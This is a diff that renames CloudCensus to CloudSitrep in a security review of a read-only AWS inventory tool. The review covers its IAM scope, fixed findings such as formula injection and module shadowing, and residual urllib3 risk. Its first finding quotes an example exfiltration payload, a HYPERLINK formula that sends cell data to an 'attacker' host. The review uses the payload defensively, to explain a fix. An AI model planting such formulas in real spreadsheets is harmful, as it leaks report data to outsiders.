@@ -1,21 +1,21 @@
-# CloudCensus security review
+# CloudSitrep security review
 
-Reviewed 2026-12-14 for v0.5.0 (CloudCensus code, `run.sh`, and every bundled third-party package).
+Reviewed 2026-12-14 for v0.5.0 (CloudSitrep code, `run.sh`, and every bundled third-party package).
 
-## What CloudCensus can and cannot do
+## What CloudSitrep can and cannot do
 
-- **Read-only in AWS.** The IAM policy (`policies/cloudcensus-readonly.json`, generated from the collectors' declared actions) has 80 actions. All are `Describe*`, `List*` or `Get*`, apart from `iam:GenerateCredentialReport` (asks IAM to build its standard credentials report and changes no configuration; it's in AWS's own `SecurityAudit` policy) and `apigateway:GET`. `apigateway:GET` is limited to the `/restapis` and `/apis` list resources, because on `*` it could read API key values. There are no create, put, update, delete, attach, tag, start, stop or invoke calls (checked by scanning the source code), so a role with this policy can't change anything.
+- **Read-only in AWS.** The IAM policy (`policies/cloudsitrep-readonly.json`, generated from the collectors' declared actions) has 80 actions. All are `Describe*`, `List*` or `Get*`, apart from `iam:GenerateCredentialReport` (asks IAM to build its standard credentials report and changes no configuration; it's in AWS's own `SecurityAudit` policy) and `apigateway:GET`. `apigateway:GET` is limited to the `/restapis` and `/apis` list resources, because on `*` it could read API key values. There are no create, put, update, delete, attach, tag, start, stop or invoke calls (checked by scanning the source code), so a role with this policy can't change anything.
 - **No secrets collected.** It doesn't read Lambda environment variables, EC2 user data, SSM parameter values, access key secrets or API keys. For Secrets Manager it calls only `ListSecrets`, which returns names, rotation settings and last-access dates, never `GetSecretValue`. A test checks that the policy contains no `GetSecretValue`, `GetParameter` or `Decrypt`. It doesn't print or store credentials.
 - **No outbound traffic except AWS APIs**, over TLS with certificate verification on (boto3's default; it's never turned off).
 - **No shell execution, `eval`, `exec` or pickle**, and no downloads or installs at runtime.
-- **Writes only** to the output folder (`~/cloudcensus-output` by default). Files are created readable only by you (`umask 077`, so mode 600/700).
+- **Writes only** to the output folder (`~/cloudsitrep-output` by default). Files are created readable only by you (`umask 077`, so mode 600/700).
 
 ## Findings and fixes
 
 | # | Severity | Finding | Fix |
 |---|---|---|---|
-| 1 | **High** | **Spreadsheet formula injection.** A tag, name or description starting with `=`, such as `=HYPERLINK("http://attacker/?d="&A1,"Click")`, became a live formula in the Excel report, and anything starting with `= + - @` did the same in the CSVs once opened in Excel. Anyone able to tag a resource could exfiltrate report data, or trigger DDE/commands, when the report was opened. | Every Excel cell is written as plain text (CloudCensus never writes formulas). CSV cells starting with `= + - @ TAB CR` are prefixed with `'`, following the OWASP guidance. A regression test plants malicious tags and checks for zero formulas. |
-| 2 | **Medium** | **Module shadowing from the launch folder.** `run.sh` used `python -m`, which imports from the current directory first. Starting it from a folder containing, say, `boto3/` or `zipfile.py` ran that code with your AWS credentials. | Python now runs with `-E` (ignores `PYTHON*` variables) and an explicit import path without the current directory; helper calls use `-I` (isolated). Tested with planted `boto3`, `openpyxl`, `cloudcensus`, `urllib3`, `zipfile` and `warnings` modules: none executed. |
+| 1 | **High** | **Spreadsheet formula injection.** A tag, name or description starting with `=`, such as `=HYPERLINK("http://attacker/?d="&A1,"Click")`, became a live formula in the Excel report, and anything starting with `= + - @` did the same in the CSVs once opened in Excel. Anyone able to tag a resource could exfiltrate report data, or trigger DDE/commands, when the report was opened. | Every Excel cell is written as plain text (CloudSitrep never writes formulas). CSV cells starting with `= + - @ TAB CR` are prefixed with `'`, following the OWASP guidance. A regression test plants malicious tags and checks for zero formulas. |
+| 2 | **Medium** | **Module shadowing from the launch folder.** `run.sh` used `python -m`, which imports from the current directory first. Starting it from a folder containing, say, `boto3/` or `zipfile.py` ran that code with your AWS credentials. | Python now runs with `-E` (ignores `PYTHON*` variables) and an explicit import path without the current directory; helper calls use `-I` (isolated). Tested with planted `boto3`, `openpyxl`, `cloudsitrep`, `urllib3`, `zipfile` and `warnings` modules: none executed. |
 | 3 | **Medium** | **Vulnerable bundled urllib3 2.6.3** (CVE-2026-44431, CVE-2026-44432, CVE-2026-97687/8/9). On Python 3.9 it was also outside the range botocore supports. | Python 3.10+ now gets **urllib3 2.8.0** (no known CVEs). Python 3.9 gets 1.26.20; see the residual risk below. `run.sh` prefers 3.10+ whenever one is installed. |
 | 4 | Low | Report files were created with default permissions. | `umask 077`: reports are readable only by the user who ran the scan. |
 | 5 | Low | `PYTHONWARNINGS=ignore` hid all warnings, including security ones. | Only boto3's Python-3.9 deprecation notice is suppressed now. |
@@ -26,22 +26,22 @@ Reviewed 2026-12-14 for v0.5.0 (CloudCensus code, `run.sh`, and every bundled th
 
 - **The integrity check catches accidents, not tampering.** `SHA256SUMS` ships inside the bundle it describes, so anyone who can change a file can also regenerate it. The real control is comparing the bundle and manifest digests with the values recorded when the version was approved. They're published in the GitHub Release notes for each version and printed by `./run.sh verify`.
 - **The audit log is a convenience, not a protected audit record.** It's an append-mode file in the CloudShell home directory, so the user can edit it and AWS removes inactive home directories. CloudTrail is the authoritative record of every API call.
-- **Bundled botocore freezes AWS endpoint data** at build time. Regions or FIPS hosts AWS adds later need a newer CloudCensus release.
-- **Workbook properties name CloudCensus** as the producing application (with version, manifest digest and scan status). They're informational, not a signature.
+- **Bundled botocore freezes AWS endpoint data** at build time. Regions or FIPS hosts AWS adds later need a newer CloudSitrep release.
+- **Workbook properties name CloudSitrep** as the producing application (with version, manifest digest and scan status). They're informational, not a signature.
 
 ## Residual risk (accepted)
 
-**Python 3.9 + urllib3 1.26.20.** This only applies when CloudShell has no Python 3.10+ and no installed boto3. botocore only supports urllib3 1.26.x on Python 3.9, and that branch has unfixed CVEs. They don't apply to how CloudCensus uses it:
+**Python 3.9 + urllib3 1.26.20.** This only applies when CloudShell has no Python 3.10+ and no installed boto3. botocore only supports urllib3 1.26.x on Python 3.9, and that branch has unfixed CVEs. They don't apply to how CloudSitrep uses it:
 - *Redirect / header-leak CVEs (CVE-2025-50181, CVE-2026-44431):* botocore calls urllib3 with `retries=Retry(False)`, so urllib3 never follows redirects.
 - *Decompression-bomb CVEs (CVE-2025-66418, CVE-2025-66471, CVE-2026-21441, CVE-2026-97688):* botocore calls with `decode_content=False`, so urllib3 never decompresses responses.
-- *Chunked-read memory CVE (CVE-2026-97689):* this needs a malicious server. CloudCensus only talks to AWS API endpoints over verified TLS.
+- *Chunked-read memory CVE (CVE-2026-97689):* this needs a malicious server. CloudSitrep only talks to AWS API endpoints over verified TLS.
 - *HTTPS-proxy TLS CVE (CVE-2026-97687):* this needs a separately configured HTTPS proxy, which CloudShell doesn't use.
 
 To remove even this, install a newer Python once in CloudShell (`sudo dnf install -y python3.11`). `run.sh` then uses it automatically, with urllib3 2.8.0.
 
 ## How this was checked
 
-- `bandit -r cloudcensus`: no issues.
+- `bandit -r cloudsitrep`: no issues.
 - `shellcheck -S style run.sh`: clean.
 - `pip-audit` on every bundled package: no known vulnerabilities in the Python 3.10+ stack.
 - An AST scan of all boto3 calls, plus a scan of the IAM policy for non-read actions.
@@ -51,5 +51,5 @@ To remove even this, install a newer Python once in CloudShell (`sudo dnf instal
 Re-run the checks any time:
 ```bash
 pip install bandit pip-audit
-bandit -r cloudcensus && pip-audit -r <(pip freeze) && pytest
+bandit -r cloudsitrep && pip-audit -r <(pip freeze) && pytest
 ```
